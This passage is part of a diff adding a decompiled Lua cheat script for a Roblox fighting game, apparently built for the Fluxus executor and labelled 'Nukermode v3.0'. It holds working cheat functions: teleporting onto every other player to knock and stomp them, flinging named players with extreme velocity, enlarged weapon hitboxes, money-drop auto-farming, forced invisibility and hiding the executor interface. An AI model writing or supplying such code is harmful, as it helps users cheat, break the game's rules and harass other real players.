+                        if _LocalPlayer.Character and (_LocalPlayer.Character:FindFirstChild('HumanoidRootPart') and (_IsA(v479, 'Part') and (v479.Name == 'MoneyDrop' and (v479.Velocity.Magnitude <= 0.05 and (v479.Position - _LocalPlayer.Character.HumanoidRootPart.Position).Magnitude <= 10)))) then
+                            fireclickdetector(v479:FindFirstChild('ClickDetector'))
+                        end
+                    end
+
+                    local v480 = next
+                    local v481, v482 = _GetChildren(workspace.Ignored.Drop)
+
+                    while true do
+                        local v483
+
+                        v482, v483 = v480(v481, v482)
+
+                        if v482 == nil then
+                            break
+                        end
+                        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'HumanoidRootPart') and (_IsA(v483, 'Part') and (v483.Name == 'MoneyDrop' and ((v483.Position - _LocalPlayer.Character.HumanoidRootPart.Position).Magnitude > 20 and v483.Parent == v483)))) then
+                            _Destroy(v483)
+                        end
+                    end
+                end
+            end)
+            u474()
+
+            if _LocalPlayer and (_LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Head') and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and _FindFirstChild(_LocalPlayer.Character, 'HumanoidRootPart')))) then
+                local v484 = u469()
+
+                repeat
+                    task.wait()
+
+                    _CurrentCamera.CameraSubject = _FindFirstChild(v484, 'Head')
+                    _WaitForChild(_LocalPlayer.Character, 'HumanoidRootPart').CFrame = v484.Head.CFrame * _new3(0, -13, 0)
+                    v484.Head.Size = _new5(40, 40, 40)
+                    v484.Head.CanCollide = false
+                    v484.Head.Massless = true
+                    v484.Head.Transparency = 10
+
+                    u266('Combat')
+                    u269('Combat')
+                until not v484 or v484.Humanoid.Health < 0
+
+                local v485 = next
+                local v486, v487 = _GetChildren(workspace.Ignored.Drop)
+
+                while true do
+                    local v488
+
+                    v487, v488 = v485(v486, v487)
+
+                    if v487 == nil then
+                        break
+                    end
+                    if _IsA(v488, 'Part') and (v488.Name == 'MoneyDrop' and (v488.Parent and (v488.Position - _LocalPlayer.Character.HumanoidRootPart.Position).Magnitude <= 25)) then
+                        repeat
+                            task.wait()
+
+                            v484.Head.Size = _new5(0, 5, 0)
+                            _LocalPlayer.Character.HumanoidRootPart.CFrame = v488.CFrame * _new3(0, -5, 0)
+                            _CurrentCamera.CameraSubject = v488
+                        until not (v488 and v488.Parent)
+
+                        _CurrentCamera.CameraSubject = _LocalPlayer.Character:FindFirstChildWhichIsA('Humanoid')
+                    end
+                end
+            end
+        end
+    end
+end
+local function v492(p490)
+    u233.AutoBox = p490
+
+    while u233.AutoBox do
+        local _prettyransom = workspace.MAP.Map.ArenaBOX.PunchingBagInGame['pretty ransom']
+
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value)) then
+            _LocalPlayer.Character.HumanoidRootPart.CFrame = _prettyransom.CFrame * _new3(0, 0, 3)
+
+            u266('Combat')
+            u269('Combat')
+        end
+
+        u406()
+    end
+end
+local function v494(p493)
+    u233.AutoMuscle = p493
+
+    while u233.AutoMuscle do
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and (not _LocalPlayer.Character.BodyEffects['K.O'].Value and u288('HeavyWeights', '258')))) then
+            u266('[HeavyWeights]')
+        end
+
+        u406()
+    end
+end
+local function v496(p495)
+    u233.AutoLettuce = p495
+
+    while u233.AutoLettuce do
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and (not _LocalPlayer.Character.BodyEffects['K.O'].Value and u288('Lettuce', '5')))) then
+            u266('[Lettuce]')
+        end
+
+        u406()
+    end
+end
+local function v498(p497)
+    u233.Spin = p497
+
+    while u233.Spin do
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value)) then
+            _LocalPlayer.Character.HumanoidRootPart.CFrame = _LocalPlayer.Character.HumanoidRootPart.CFrame * CFrame.Angles(0, 5, 0)
+        end
+
+        _Heartbeat:Wait()
+    end
+end
+local function u504(p499, p500, p501)
+    local v502 = 0
+
+    while _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'HumanoidRootPart') and (p499.Character and (_FindFirstChild(p499.Character, 'HumanoidRootPart') and (_FindFirstChild(p499.Character, 'BodyEffects') and (_FindFirstChild(p499.Character.BodyEffects, 'Dead') and not (p499.Character.BodyEffects['K.O'].Value or p499.Character.BodyEffects.Dead.Value)))))) and v502 < (p500 or 5) do
+        local _SMG = u288('SMG', '773')
+
+        if _SMG then
+            _SMG.Grip = _new3(0, -13, 0)
+            _LocalPlayer.Character.HumanoidRootPart.CFrame = _new3(p499.Character.UpperTorso.Position) * _new3(0, -13, 0)
+
+            u266('[SMG]')
+        end
+        if p501 and not u233[p501] then
+            break
+        end
+
+        v502 = v502 + u406()
+    end
+end
+local function u509(p505, p506, p507)
+    local v508 = 0
+
+    while _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'HumanoidRootPart') and (p505.Character and (_FindFirstChild(p505.Character, 'UpperTorso') and (_FindFirstChild(p505.Character, 'BodyEffects') and (p505.Character.BodyEffects['K.O'].Value and not (p505.Character.BodyEffects.Grabbed.Value or p505.Character.BodyEffects.Dead.Value)))))) and v508 < (p506 or 5) do
+        _LocalPlayer.Character.HumanoidRootPart.CFrame = _new3(p505.Character.UpperTorso.Position) * _new3(0, 4, 0)
+
+        _FireServer(_MainEvent, 'Stomp')
+
+        if p507 and not u233[p507] then
+            break
+        end
+
+        v508 = v508 + u406()
+    end
+end
+local function v516(p510)
+    u233.KnockAll = p510
+
+    local v511 = nil
+
+    while u233.KnockAll do
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value)) then
+            v511 = v511 or _LocalPlayer.Character.HumanoidRootPart.CFrame
+
+            local v512 = next
+            local v513, v514 = _GetChildren(_Players)
+
+            while true do
+                local v515
+
+                v514, v515 = v512(v513, v514)
+
+                if v514 == nil then
+                    break
+                end
+                if v515.Name ~= _LocalPlayer.Name then
+                    u504(v515, 5, 'KnockAll')
+                end
+            end
+        end
+
+        u406()
+    end
+
+    if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'HumanoidRootPart') and v511) then
+        _LocalPlayer.Character.HumanoidRootPart.CFrame = v511
+    end
+    if _LocalPlayer.Character and _FindFirstChild(_LocalPlayer.Character, 'Humanoid') then
+        _CurrentCamera.CameraSubject = _LocalPlayer.Character.Humanoid
+    end
+end
+local function v522(p517)
+    u233.Stompfarm = p517
+
+    while u233.Stompfarm do
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value)) then
+            local v518 = next
+            local v519, v520 = _GetChildren(_Players)
+
+            while true do
+                local v521
+
+                v520, v521 = v518(v519, v520)
+
+                if v520 == nil then
+                    break
+                end
+                if v521 ~= _LocalPlayer then
+                    u509(v521, 5, 'Stompfarm')
+                end
+            end
+
+            _LocalPlayer.Character.HumanoidRootPart.CFrame = _new3(0, 1000000, 0)
+        end
+
+        u406()
+    end
+
+    u320()
+end
+local function v523()
+    game.Lighting.GlobalShadows = true
+    game.Lighting.Ambient = Color3.new(0, 0, 0)
+    game.Lighting.FogEnd = _huge
+end
+local function v528()
+    local v524 = next
+    local v525, v526 = _GetDescendants(workspace)
+
+    while true do
+        local v527
+
+        v526, v527 = v524(v525, v526)
+
+        if v526 == nil then
+            break
+        end
+        if v527.ClassName == 'Part' or (v527.ClassName == 'SpawnLocation' or (v527.ClassName == 'WedgePart' or (v527.ClassName == 'Terrain' or v527.ClassName == 'MeshPart'))) then
+            v527.Material = 'Plastic'
+        end
+    end
+end
+local function v533()
+    local v529 = next
+    local v530, v531 = _GetDescendants(_LocalPlayer.Character.Humanoid)
+
+    while true do
+        local v532
+
+        v531, v532 = v529(v530, v531)
+
+        if v531 == nil then
+            break
+        end
+        if _IsA(v532, 'NumberValue') then
+            _Destroy(v532)
+        end
+    end
+end
+local function v537()
+    if _FindFirstChild(_LocalPlayer.Backpack, 'Fake Macro') then
+        _FindFirstChild(_LocalPlayer.Backpack, 'Fake Macro')
+    end
+
+    local u534 = _LocalPlayer.Character:FindFirstChildOfClass('Humanoid'):LoadAnimation(_ReplicatedStorage.ClientAnimations.Crouching)
+
+    tool = _new('Tool')
+    tool.RequiresHandle = false
+    tool.Name = 'Fake Macro'
+
+    tool.Equipped:connect(function()
+        local _Animation2 = _new('Animation')
+
+        _Animation2.AnimationId = 'rbxassetid://3189777795'
+
+        local v536 = _LocalPlayer.Character.Humanoid:LoadAnimation(_Animation2)
+
+        v536:Play()
+        wait(1.5)
+        v536:Stop()
+
+        u534.Looped = true
+
+        u534:Play()
+
+        _LocalPlayer.Character.Humanoid.Name = 'Humz'
+        _LocalPlayer.Character.Humz.WalkSpeed = 150
+    end)
+    tool.Unequipped:connect(function()
+        _LocalPlayer.Character.Humz.Name = 'Humanoid'
+
+        u534:Stop()
+        u534.Looped:Disconnect()
+    end)
+
+    tool.Parent = _LocalPlayer.Backpack
+
+    _LocalPlayer.CharacterAdded:connect(function()
+        tool.Parent = _LocalPlayer.Backpack
+    end)
+end
+local function v539()
+    mouse = _LocalPlayer:GetMouse()
+    tool = _new('Tool')
+    tool.RequiresHandle = false
+    tool.Name = 'Teleport'
+
+    tool.Activated:connect(function()
+        local _Hit = mouse.Hit
+
+        _LocalPlayer.Character.HumanoidRootPart.CFrame = _new3(_Hit.X, _Hit.Y, _Hit.Z)
+    end)
+
+    tool.Parent = _LocalPlayer.Backpack
+
+    _LocalPlayer.CharacterAdded:connect(function()
+        tool.Parent = _LocalPlayer.Backpack
+    end)
+end
+local function v545()
+    mouse = _LocalPlayer:GetMouse()
+    tool = _new('Tool')
+    tool.RequiresHandle = false
+    tool.Name = 'webswing'
+
+    local _Animation3 = _new('Animation')
+
+    _Animation3.AnimationId = 'rbxassetid://3541044388'
+
+    local u541 = _LocalPlayer.Character.Humanoid:LoadAnimation(_Animation3)
+
+    tool.Activated:connect(function()
+        if not _FindFirstChild(workspace, 'RopeConstraint') then
+            u541 = _LocalPlayer.Character.Humanoid:LoadAnimation(_Animation3)
+
+            local v542
+
+            if mouse.Target and (1000 > (mouse.Hit.p - _LocalPlayer.Character.HumanoidRootPart.Position).Magnitude and not (_FindFirstChild(mouse.Target.Parent, 'Humanoid') or _IsA(mouse.Target, 'Accessory'))) then
+                v542 = _new('RopeConstraint', workspace)
+                v542.Color = BrickColor.new('White')
+                v542.Visible = true
+                v542.Thickness = 0.2
+
+                u541:Play()
+
+                local _Attachment = _new('Attachment', mouse.Target)
+                local _Attachment2 = _new('Attachment', _LocalPlayer.Character.HumanoidRootPart)
+
+                _Attachment2.WorldPosition = _new5(_LocalPlayer.Character.RightHand.Position.X, _LocalPlayer.Character.RightHand.Position.Y, _LocalPlayer.Character.RightHand.Position.Z)
+                _Attachment.WorldPosition = mouse.Hit.p
+                v542.Attachment0 = _Attachment
+                v542.Attachment1 = _Attachment2
+                v542.Length = (_Attachment2.WorldPosition - _Attachment.WorldPosition).Magnitude + 1.2
+
+                while v542.Length > 5 do
+                    wait()
+
+                    v542.Length = v542.Length - 6
+                end
+            else
+                v542 = nil
+            end
+
+            v542.Length = 0
+
+            if _FindFirstChild(workspace, 'RopeConstraint') then
+                Workspace.RopeConstraint:Destroy()
+            end
+
+            u541:Stop()
+        end
+    end)
+
+    tool.Parent = _LocalPlayer.Backpack
+
+    _LocalPlayer.CharacterAdded:connect(function()
+        tool.Parent = _LocalPlayer.Backpack
+    end)
+end
+local function v547()
+    if _LocalPlayer.Character and _FindFirstChild(_LocalPlayer.Character, 'LowerTorso') then
+        local _Position3 = _LocalPlayer.Character.HumanoidRootPart.Position
+
+        _CurrentCamera.CameraType = 'Scriptable'
+        _LocalPlayer.Character.HumanoidRootPart.CFrame = _new3(-113.54537963867188, -58.60375213623047, 145.1428680419922)
+
+        wait(0.2)
+        _LocalPlayer.Character.HumanoidRootPart:BreakJoints()
+        wait(0.2)
+
+        _CurrentCamera.CameraType = 'Custom'
+        _LocalPlayer.Character.HumanoidRootPart.CFrame = _new3(_Position3)
+    else
+        Notification('Already Invisible')
+    end
+end
+local function u565(p548, p549, p550, p551, p552)
+    local _Animate = _LocalPlayer.Character.Animate
+    local _idle = _Animate.idle
+    local _walk = _Animate.walk
+    local _run = _Animate.run
+    local _jump = _Animate.jump
+    local _fall = _Animate.fall
+    local _Animation1 = _idle.Animation1
+    local _Animation22 = _idle.Animation2
+    local _RunAnim = _run.RunAnim
+    local _JumpAnim = _jump.JumpAnim
+    local _WalkAnim = _walk.WalkAnim
+    local _FallAnim = _fall.FallAnim
+
+    _idle.Parent = nil
+    _run.Parent = nil
+    _walk.Parent = nil
+    _jump.Parent = nil
+    _fall.Parent = nil
+
+    wait(1.5)
+
+    _Animation1.AnimationId = 'http://www.roblox.com/asset/?id=' .. p548
+    _Animation22.AnimationId = 'http://www.roblox.com/asset/?id=' .. p548
+    _RunAnim.AnimationId = 'http://www.roblox.com/asset/?id=' .. p550
+    _WalkAnim.AnimationId = 'http://www.roblox.com/asset/?id=' .. p549
+    _JumpAnim.AnimationId = 'http://www.roblox.com/asset/?id=' .. p551
+    _FallAnim.AnimationId = 'http://www.roblox.com/asset/?id=' .. p552
+
+    wait(2)
+
+    _idle.Parent = _Animate
+    _run.Parent = _Animate
+    _walk.Parent = _Animate
+    _jump.Parent = _Animate
+    _fall.Parent = _Animate
+end
+local function v566()
+    u565(3489171152, 3489173414, 3489173414)
+end
+local function v573()
+    local _Animate2 = _LocalPlayer.Character.Animate
+    local _idle2 = _Animate2.idle
+    local _ = _Animate2.walk
+    local _run2 = _Animate2.run
+    local _ = _Animate2.jump
+    local _ = _Animate2.fall
+    local _Animation12 = _idle2.Animation1
+    local _Animation23 = _idle2.Animation2
+    local _RunAnim2 = _run2.RunAnim
+
+    _idle2.Parent = nil
+    _run2.Parent = nil
+
+    wait(2)
+
+    _Animation12.AnimationId = 'http://www.roblox.com/asset/?id=3489171152'
+    _Animation23.AnimationId = 'http://www.roblox.com/asset/?id=3489171152'
+    _RunAnim2.AnimationId = 'http://www.roblox.com/asset/?id=3489173414'
+
+    wait(2)
+
+    _idle2.Parent = _Animate2
+    _run2.Parent = _Animate2
+end
+local function u574()
+    if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value)) then
+        _LocalPlayer.Character.HumanoidRootPart.CFrame = _Players[u233.Target].Character.HumanoidRootPart.CFrame
+    end
+end
+local function u576(p575)
+    u233.ViewingTarget = p575
+
+    if u233.Connections.ViewTarget then
+        u233.Connections.ViewTarget:Disconnect()
+
+        u233.Connections.ViewTarget = nil
+    end
+    if u233.ViewingTarget then
+        u233.Connections.ViewTarget = _RunService.RenderStepped:Connect(function()
+            if _Players[u233.Target].Character and _FindFirstChild(_Players[u233.Target].Character, 'Humanoid') then
+                if _FindFirstChild(_Players[u233.Target].Character, 'BodyEffects') and _FindFirstChild(_LocalPlayer.PlayerGui, 'MainScreenGui') then
+                    if _FindFirstChild(_Players[u233.Target].Character.BodyEffects, 'Defense') then
+                        _LocalPlayer.PlayerGui.MainScreenGui.Bar.Energy.bar.Size = _new2(_Players[u233.Target].Character.BodyEffects.Defense.Value / 100 * 0.95, 0, 0.83, 0)
+                    end
+                    if _FindFirstChild(_Players[u233.Target].Character.BodyEffects, 'Armor') then
+                        _LocalPlayer.PlayerGui.MainScreenGui.Bar.Armor.bar.Size = _new2(_Players[u233.Target].Character.BodyEffects.Armor.Value / 100 * 0.95, 0, 0.83, 0)
+                    end
+
+                    _LocalPlayer.PlayerGui.MainScreenGui.Bar.HP.bar.Size = _new2(_Players[u233.Target].Character.Humanoid.Health / _Players[u233.Target].Character.Humanoid.MaxHealth * 0.95, 0, 0.83, 0)
+                end
+
+                workspace.CurrentCamera.CameraSubject = _Players[u233.Target].Character.Humanoid
+            elseif _LocalPlayer.Character and _FindFirstChild(_LocalPlayer.Character, 'Humanoid') then
+                workspace.CurrentCamera.CameraSubject = _LocalPlayer.Character.Humanoid
+            end
+        end)
+    elseif _LocalPlayer.Character and _FindFirstChild(_LocalPlayer.Character, 'Humanoid') then
+        workspace.CurrentCamera.CameraSubject = _LocalPlayer.Character.Humanoid
+    end
+end
+local function v580(p577)
+    u233.StompTarget = p577
+
+    while u233.StompTarget do
+        local v578 = nil
+
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value)) then
+            local v579 = v578 or _LocalPlayer.Character.HumanoidRootPart.CFrame
+
+            u509(_Players[u233.Target], 5, 'StompTarget')
+
+            _LocalPlayer.Character.HumanoidRootPart.CFrame = v579
+        end
+
+        u406()
+    end
+end
+
+local u581 = {}
+local u582 = 0
+
+_Heartbeat:connect(function()
+    local v583 = next
+    local v584, v585 = _GetChildren(workspace.Players)
+
+    while true do
+        local v586
+
+        v585, v586 = v583(v584, v585)
+
+        if v585 == nil then
+            break
+        end
+        if not (_FindFirstChild(v586.UpperTorso, 'OriginalSize') or _find(u581, v586.Name)) then
+            _insert(u581, v586.Name)
+
+            u582 = u582 + 1
+        end
+    end
+end)
+
+local function v598(p587)
+    if _LocalPlayer.Character and _FindFirstChild(_LocalPlayer.Character, 'UpperTorso') and game.Players.LocalPlayer.Character.UpperTorso:FindFirstChild('OriginalSize') then
+        _LocalPlayer.Character.UpperTorso.OriginalSize:Destroy()
+    end
+
+    _LocalPlayer.CharacterAdded:connect(function()
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'UpperTorso') and _FindFirstChild(_LocalPlayer.Character.UpperTorso, 'OriginalSize')) then
+            _LocalPlayer.Character.UpperTorso.OriginalSize:Destroy()
+            p587:Refresh('Nuker User:' .. tostring(u582))
+        end
+    end)
+
+    local v588 = next
+    local v589, v590 = _GetChildren(workspace.Players)
+
+    while true do
+        local v591
+
+        v590, v591 = v588(v589, v590)
+
+        if v590 == nil then
+            break
+        end
+        if not (_FindFirstChild(v591.UpperTorso, 'OriginalSize') or _find(u581, v591.Name)) then
+            _insert(u581, v591.Name)
+
+            u582 = u582 + 1
+        end
+    end
+
+    local v592 = next
+    local v593, v594 = _Players:GetPlayers()
+
+    while true do
+        local v595
+
+        v594, v595 = v592(v593, v594)
+
+        if v594 == nil then
+            break
+        end
+
+        v595.CharacterAdded:connect(function(p596)
+            p587:Refresh('Nuker User:' .. tostring(u582))
+
+            if _FindFirstChild(p596, 'UpperTorso') and not (_FindFirstChild(p596.UpperTorso, 'OriginalSize') or _find(u581, p596.Name)) then
+                _insert(u581, p596.Name)
+
+                u582 = u582 + 1
+
+                p587:Refresh('Nuker User:' .. tostring(u582))
+            end
+        end)
+    end
+
+    p587:Refresh('Nuker User:' .. tostring(u582))
+    _Players.PlayerRemoving:connect(function(p597)
+        if p597.Character and (_FindFirstChild(p597.Character, 'UpperTorso') and (not _FindFirstChild(p597.Character.UpperTorso, 'OriginalSize') and _find(u581, p597.Name))) then
+            table.remove(u581, p597.Name)
+
+            u582 = u582 - 1
+
+            p587:Refresh('Nuker User:' .. tostring(u582))
+        end
+    end)
+end
+local function v608(p599)
+    u233.AntiFling = p599
+
+    _RunService.Stepped:Connect(function()
+        local v600 = next
+        local v601, v602 = _GetChildren(workspace.Players)
+
+        while true do
+            local v603
+
+            v602, v603 = v600(v601, v602)
+
+            if v602 == nil then
+                break
+            end
+            if u233.AntiFling and (v603 ~= _LocalPlayer.Character and (_FindFirstChild(v603, 'HumanoidRootPart') and v603.HumanoidRootPart.Velocity.Magnitude >= 40)) then
+                local v604 = next
+                local v605, v606 = _GetDescendants(v603)
+
+                while true do
+                    local v607
+
+                    v606, v607 = v604(v605, v606)
+
+                    if v606 == nil then
+                        break
+                    end
+                    if _IsA(v607, 'BasePart') then
+                        v607.CanCollide = false
+                    end
+                end
+            end
+        end
+    end)
+end
+local function v611(p609)
+    u233.BringCrossbowTarget = p609
+
+    local _Crossbow = u288('Crossbow', '155')
+
+    getgenv().Bring = false
+
+    if u233.BringCrossbowTarget and _Crossbow then
+        _LocalPlayer.Backpack['[Crossbow]'].Equipped:connect(function()
+            _G.bring = true
+        end)
+        _LocalPlayer.Backpack['[Crossbow]'].Unequipped:connect(function()
+            _G.bring = false
+        end)
+
+        if u233.Target then
+            local _ = _Players[u233.Target].Character.HumanoidRootPart.CFrame
+        end
+
+        _RunService.RenderStepped:Connect(function()
+            if _G.bring == true and _FindFirstChild(workspace, 'Arrow') then
+                workspace.Arrow.CFrame = _Players[u233.Target].Character.HumanoidRootPart.CFrame
+                _Players[u233.Target].Character.HumanoidRootPart.CFrame = _LocalPlayer.Character.HumanoidRootPart.CFrame * _new3(0, -1, -10)
+            end
+        end)
+    end
+end
+local function u612()
+    return _FindFirstChild(_CoreGui, 'FluxusAndroidUI', true)
+end
+local function v615(p613)
+    u233.HideFluxus = p613
+
+    local v614 = u612()
+
+    if u233.HideFluxus then
+        v614.Enabled = false
+    else
+        v614.Enabled = true
+    end
+end
+local function v652()
+    local _ScreenGui4 = _new('ScreenGui')
+    local _Frame = _new('Frame')
+    local _TextButton4 = _new('TextButton')
+    local _TextLabel = _new('TextLabel')
+    local _TextButton5 = _new('TextButton')
+    local _TextButton6 = _new('TextButton')
+    local _ImageLabel = _new('ImageLabel')
+    local _TextButton7 = _new('TextButton')
+    local _TextButton8 = _new('TextButton')
+    local _TextButton9 = _new('TextButton')
+    local _TextButton10 = _new('TextButton')
+    local _TextButton11 = _new('TextButton')
+    local _TextButton12 = _new('TextButton')
+    local _TextBox = _new('TextBox')
+
+    player = game:GetService('Players').LocalPlayer
+    UIS = game:GetService('UserInputService')
+    RS = game:GetService('RunService')
+
+    game.Players.LocalPlayer:GetMouse()
+
+    _ScreenGui4.Parent = _CoreGui
+    _ScreenGui4.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    _Frame.Parent = _ScreenGui4
+    _Frame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+    _Frame.BorderColor3 = Color3.fromRGB(27, 42, 53)
+    _Frame.Position = _new2(0.161198288, 0, 0.16609785, 0)
+    _Frame.Size = _new2(0, 474, 0, 225)
+    _Frame.Active = true
+    _Frame.Draggable = true
+    _TextButton4.Name = 'Fling'
+    _TextButton4.Parent = _Frame
+    _TextButton4.BackgroundColor3 = Color3.fromRGB(116, 116, 116)
+    _TextButton4.BorderColor3 = Color3.fromRGB(62, 62, 62)
+    _TextButton4.Position = _new2(0.0506329238, 0, 0.240624964, 0)
+    _TextButton4.Size = _new2(0, 118, 0, 36)
+    _TextButton4.Font = Enum.Font.GothamSemibold
+    _TextButton4.Text = 'Fling'
+    _TextButton4.TextColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton4.TextSize = 14
+
+    _TextButton4.MouseButton1Down:connect(function()
+        if _TextButton4.Text ~= 'Fling' then
+            _TextButton4.Text = 'Fling'
+        else
+            _TextButton4.Text = 'Unfling'
+
+            local u630 = nil
+            local _Position4 = player.Character.HumanoidRootPart.Position
+
+            local function u636()
+                local _, v635 = pcall(function()
+                    local _Character = game.Players:FindFirstChild(_TextBox.Text).Character
+
+                    if _Character and player.Character then
+                        FlingTorso = _Character.UpperTorso
+
+                        local v633 = 3.85
+                        local v634 = 6
+
+                        if _Character.Humanoid.MoveDirection.X >= 0 then
+                            if _Character.Humanoid.MoveDirection.X <= 0 then
+                                xchange = 0
+                            else
+                                xchange = v634
+                            end
+                        else
+                            xchange = -v634
+                        end
+                        if _Character.Humanoid.MoveDirection.Z >= 0 then
+                            if _Character.Humanoid.MoveDirection.Z <= 0 then
+                                zchange = 0
+                            else
+                                zchange = v634
+                            end
+                        else
+                            zchange = -v634
+                        end
+                        if player.Character then
+                            player.Character:FindFirstChildWhichIsA('Humanoid'):ChangeState(11)
+
+                            player.Character.HumanoidRootPart.CFrame = CFrame.new(FlingTorso.Position.X + math.random(-v633, v633) + xchange, FlingTorso.Position.Y, FlingTorso.Position.Z + math.random(-v633, v633) + zchange) * CFrame.Angles(math.rad(player.Character.HumanoidRootPart.Orientation.X + 350), math.rad(player.Character.HumanoidRootPart.Orientation.Y + 200), math.rad(player.Character.HumanoidRootPart.Orientation.Z + 240))
+                            player.Character.HumanoidRootPart.Velocity = Vector3.new(500000, 500000, 500000)
+                        end
+                    end
+                end)
+
+                if v635 then
+                    print('fling error : ' .. v635)
+                end
+            end
+            local function v638()
+                u630:Disconnect()
+
+                local v637 = _new5(0, 0, 0)
+
+                _LocalPlayer.Character.PrimaryPart.Velocity = v637
+                _LocalPlayer.Character.PrimaryPart.RotVelocity = v637
+                _LocalPlayer.Character.HumanoidRootPart.CFrame = _new3(_Position4) * CFrame.Angles(math.rad(0), math.rad(137.92), math.rad(0))
+            end
+
+            (function()
+                _Position4 = _LocalPlayer.Character.HumanoidRootPart.Position
+                u630 = _Heartbeat:Connect(u636)
+            end)()
+
+            repeat
+                wait()
+            until _TextButton4.Text == 'Fling'
+
+            v638()
+        end
+    end)
+
+    _TextLabel.Name = 'Nuker mode'
+    _TextLabel.Parent = _Frame
+    _TextLabel.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+    _TextLabel.Size = _new2(0, 474, 0, 50)
+    _TextLabel.Font = Enum.Font.SourceSans
+    _TextLabel.Text = 'Nukermode v3.0'
+    _TextLabel.TextColor3 = Color3.fromRGB(17, 255, 0)
+    _TextLabel.TextScaled = true
+    _TextLabel.TextSize = 20
+    _TextLabel.TextStrokeColor3 = Color3.fromRGB(24, 65, 243)
+    _TextLabel.TextStrokeTransparency = 0
+    _TextLabel.TextWrapped = true
+    _TextButton5.Name = 'Reach'
+    _TextButton5.Parent = _Frame
+    _TextButton5.BackgroundColor3 = Color3.fromRGB(116, 116, 116)
+    _TextButton5.BorderColor3 = Color3.fromRGB(62, 62, 62)
+    _TextButton5.Position = _new2(0.0506329201, 0, 0.387499958, 0)
+    _TextButton5.Size = _new2(0, 118, 0, 36)
+    _TextButton5.Font = Enum.Font.GothamSemibold
+    _TextButton5.Text = 'soon'
+    _TextButton5.TextColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton5.TextSize = 14
+
+    _TextButton5.MouseButton1Down:connect(function()
+        if game.Players.LocalPlayer.Character:FindFirstChildWhichIsA('Tool') then
+            game.Players.LocalPlayer.Character:FindFirstChildWhichIsA('Tool').Handle.Size = Vector3.new(50, 50, 50)
+            game.Players.LocalPlayer.Character:FindFirstChildWhichIsA('Tool').Handle.Transparency = 1
+        end
+    end)
+
+    _TextButton6.Name = 'Goto'
+    _TextButton6.Parent = _Frame
+    _TextButton6.BackgroundColor3 = Color3.fromRGB(116, 116, 116)
+    _TextButton6.BorderColor3 = Color3.fromRGB(62, 62, 62)
+    _TextButton6.Position = _new2(0.0506329201, 0, 0.537499964, 0)
+    _TextButton6.Size = _new2(0, 118, 0, 36)
+    _TextButton6.Font = Enum.Font.GothamSemibold
+    _TextButton6.Text = 'Goto'
+    _TextButton6.TextColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton6.TextSize = 14
+
+    _TextButton6.MouseButton1Down:Connect(function()
+        _LocalPlayer.Character.HumanoidRootPart.CFrame = _new3(_Players[_TextBox.Text].Character.UpperTorso.Position)
+    end)
+
+    _ImageLabel.Parent = _Frame
+    _ImageLabel.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    _ImageLabel.Position = _new2(0.761603355, 0, 0.1875, 0)
+    _ImageLabel.Size = _new2(0, 100, 0, 100)
+    _ImageLabel.Image = 'rbxasset://textures/ui/GuiImagePlaceholder.png'
+    _TextButton7.Name = 'UnGlitch'
+    _TextButton7.Parent = _Frame
+    _TextButton7.BackgroundColor3 = Color3.fromRGB(116, 116, 116)
+    _TextButton7.BorderColor3 = Color3.fromRGB(62, 62, 62)
+    _TextButton7.Position = _new2(0.0506329201, 0, 0.703125, 0)
+    _TextButton7.Size = _new2(0, 118, 0, 36)
+    _TextButton7.Font = Enum.Font.GothamSemibold
+    _TextButton7.Text = 'UnGlitch'
+    _TextButton7.TextColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton7.TextSize = 14
+
+    _TextButton7.MouseButton1Down:connect(function()
+        local v639 = next
+        local v640, v641 = _GetChildren(_LocalPlayer.Character)
+
+        while true do
+            local v642
+
+            v641, v642 = v639(v640, v641)
+
+            if v641 == nil then
+                break
+            end
+            if _IsA(v642, 'BasePart') then
+                _Destroy(v642)
+            end
+        end
+    end)
+
+    _TextButton8.Name = 'View'
+    _TextButton8.Parent = _Frame
+    _TextButton8.BackgroundColor3 = Color3.fromRGB(116, 116, 116)
+    _TextButton8.BorderColor3 = Color3.fromRGB(62, 62, 62)
+    _TextButton8.Position = _new2(0.35864979, 0, 0.240624994, 0)
+    _TextButton8.Size = _new2(0, 118, 0, 36)
